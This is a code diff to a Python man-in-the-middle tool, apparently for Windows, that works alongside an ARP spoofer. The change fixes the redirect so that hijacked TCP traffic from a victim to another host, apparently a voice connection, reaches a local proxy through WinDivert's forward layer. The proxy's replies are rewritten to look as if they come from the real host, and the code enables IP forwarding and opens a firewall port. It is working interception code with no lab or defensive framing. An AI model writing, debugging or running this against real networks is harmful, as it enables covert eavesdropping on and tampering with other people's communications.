@@ -339,11 +339,21 @@ class ArpSpoofer:
 class TransparentRedirect:
     """Rewrites hijacked traffic so C's local proxy can handle it invisibly.
 
-    Inbound  A -> B:PORT        becomes   A -> C:PROXY_PORT   (our proxy accepts it)
-    Outbound C:PROXY_PORT -> A  becomes   B:PORT -> A         (A believes it is B)
+    TWO WinDivert handles are needed because the two directions live on DIFFERENT
+    WinDivert layers:
 
-    The proxy's own onward connection to the real B is NOT matched by the filter,
-    so it passes through untouched.
+      * A -> B:PORT is a FORWARDED packet - it is addressed to B's IP, not ours, so
+        it only appears on the NETWORK_FORWARD layer (the "just passing through"
+        channel). A single NETWORK-layer handle - the old bug - never saw it, so IP
+        forwarding quietly relayed A's message to B and the proxy caught nothing.
+        We rewrite it to C:PROXY_PORT so Windows delivers it to our local proxy.
+
+      * The proxy's reply C:PROXY_PORT -> A is a LOCAL outbound packet (it comes
+        from our own socket), so it appears on the normal NETWORK layer. We rewrite
+        its source to B:PORT so A believes the reply came from B.
+
+    The proxy's own onward connection to the real B is not matched by either
+    filter, so it passes through untouched.
     """
 
     def __init__(self, c_ip, b_ip, victim_port=None, proxy_port=PROXY_PORT, on_log=print):
@@ -352,78 +362,116 @@ class TransparentRedirect:
         self.victim_port = victim_port if victim_port is not None else config.PORT
         self.proxy_port = proxy_port
         self.on_log = on_log
-        self._divert = None
-        self._thread = None
+        self._fwd_divert = None       # NETWORK_FORWARD handle: catches A->B
+        self._inject = None           # NETWORK handle: send-only, delivers to proxy
+        self._net_divert = None       # NETWORK handle: catches our reply to A
+        self._threads = []
         self._stop = False
 
-    def _filter(self):
-        return ("tcp and ("
-                "(inbound and ip.DstAddr == " + self.b_ip
-                + " and tcp.DstPort == " + str(self.victim_port) + ") or "
-                "(outbound and ip.SrcAddr == " + self.c_ip
-                + " and tcp.SrcPort == " + str(self.proxy_port) + "))")
+    # Hijacked A->B transit packets. No inbound/outbound keyword here: on the
+    # forward layer the packet is neither to nor from us, the filter alone narrows
+    # it to exactly the A->B voice connection.
+    def _fwd_filter(self):
+        return ("tcp and ip.DstAddr == " + self.b_ip
+                + " and tcp.DstPort == " + str(self.victim_port))
 
-    def _loop(self):
+    # Our proxy's replies back to A: normal local outbound packets.
+    def _net_filter(self):
+        return ("outbound and tcp and ip.SrcAddr == " + self.c_ip
+                + " and tcp.SrcPort == " + str(self.proxy_port))
+
+    def _forward_loop(self):
         try:
-            self._divert = pydivert.WinDivert(self._filter())
-            self._divert.open()
+            self._fwd_divert = pydivert.WinDivert(
+                self._fwd_filter(), layer=pydivert.Layer.NETWORK_FORWARD)
+            self._fwd_divert.open()
+            # Send-only NETWORK handle. We re-inject the hijacked packet through
+            # this one as a LOCAL inbound packet (see the loop below). Filter
+            # "false" matches nothing, so it never steals real traffic.
+            self._inject = pydivert.WinDivert("false")
+            self._inject.open()
         except Exception as error:
-            self.on_log("WinDivert could not start: " + str(error)
+            self.on_log("WinDivert (forward) could not start: " + str(error)
                         + "   (are you Administrator? is WinDivert/Npcap installed?)")
             return
 
         self.on_log("WinDivert redirect active:  A->B:" + str(self.victim_port)
                     + "  =>  local proxy :" + str(self.proxy_port))
         in_count = 0          # hijacked A->B packets that actually reached us
-        out_count = 0         # proxy replies we disguised as coming from B
         try:
-            for packet in self._divert:
+            for packet in self._fwd_divert:
                 if self._stop:
                     break
-                if (packet.is_inbound and packet.dst_addr == self.b_ip
-                        and packet.dst_port == self.victim_port):
-                    # Hijacked A->B packet: send it to our local proxy instead.
-                    in_count += 1
-                    if in_count == 1:
-                        self.on_log("    >> First hijacked A->B packet ARRIVED at C "
-                                    "- the ARP spoof is working, redirecting to proxy.")
-                    packet.dst_addr = self.c_ip
-                    packet.dst_port = self.proxy_port
-                elif (packet.is_outbound and packet.src_addr == self.c_ip
-                      and packet.src_port == self.proxy_port):
-                    # Proxy's reply to A: disguise it as coming from B.
-                    out_count += 1
-                    if out_count == 1:
-                        self.on_log("    << First proxy reply sent back to A disguised as B.")
-                    packet.src_addr = self.b_ip
-                    packet.src_port = self.victim_port
+                in_count += 1
+                if in_count == 1:
+                    self.on_log("    >> First hijacked A->B packet ARRIVED at C "
+                                "- the ARP spoof is working, redirecting to proxy.")
+                packet.dst_addr = self.c_ip
+                packet.dst_port = self.proxy_port
+                # The packet is now addressed to US. Re-inject it as a LOCAL
+                # inbound NETWORK packet so Windows delivers it to the proxy
+                # socket. Sending it back on the forward handle instead would make
+                # Windows try to forward it to itself and silently drop it - that
+                # was why "ARRIVED at C" printed but the proxy saw nothing.
+                packet.wd_addr.Layer = int(pydivert.Layer.NETWORK)
+                packet.direction = pydivert.Direction.INBOUND
                 # pydivert recalculates the IP/TCP checksums on send() for us.
-                self._divert.send(packet)
+                self._inject.send(packet)
         except Exception as error:
             if not self._stop:
-                self.on_log("WinDivert loop ended: " + str(error))
+                self.on_log("WinDivert forward loop ended: " + str(error))
+
+    def _network_loop(self):
+        try:
+            self._net_divert = pydivert.WinDivert(self._net_filter())
+            self._net_divert.open()
+        except Exception as error:
+            self.on_log("WinDivert (reply) could not start: " + str(error))
+            return
+
+        out_count = 0         # proxy replies we disguised as coming from B
+        try:
+            for packet in self._net_divert:
+                if self._stop:
+                    break
+                out_count += 1
+                if out_count == 1:
+                    self.on_log("    << First proxy reply sent back to A disguised as B.")
+                packet.src_addr = self.b_ip
+                packet.src_port = self.victim_port
+                self._net_divert.send(packet)
+        except Exception as error:
+            if not self._stop:
+                self.on_log("WinDivert reply loop ended: " + str(error))
 
     def start(self):
         if not PYDIVERT_OK:
             raise RuntimeError("pydivert is required for the redirect: " + PYDIVERT_ERROR)
         # Must come BEFORE the redirect: without IP forwarding, Windows drops the
-        # diverted A->B transit packet and WinDivert never sees it (A times out).
+        # diverted A->B transit packet before it even reaches the forward layer.
         enable_ip_forwarding(self.on_log)
         open_firewall(self.proxy_port, self.on_log)
         self._stop = False
-        self._thread = threading.Thread(target=self._loop, daemon=True)
-        self._thread.start()
+        self._threads = [
+            threading.Thread(target=self._forward_loop, daemon=True),
+            threading.Thread(target=self._network_loop, daemon=True),
+        ]
+        for thread in self._threads:
+            thread.start()
 
     def stop(self):
         self._stop = True
-        if self._divert is not None:
-            try:
-                self._divert.close()
-            except Exception:
-                pass
-            self._divert = None
+        for divert in (self._fwd_divert, self._inject, self._net_divert):
+            if divert is not None:
+                try:
+                    divert.close()
+                except Exception:
+                    pass
+        self._fwd_divert = None
+        self._inject = None
+        self._net_divert = None
         close_firewall(self.on_log)
         disable_ip_forwarding(self.on_log)
-        if self._thread is not None:
-            self._thread.join(timeout=3)
-            self._thread = None
+        for thread in self._threads:
+            thread.join(timeout=3)
+        self._threads = []
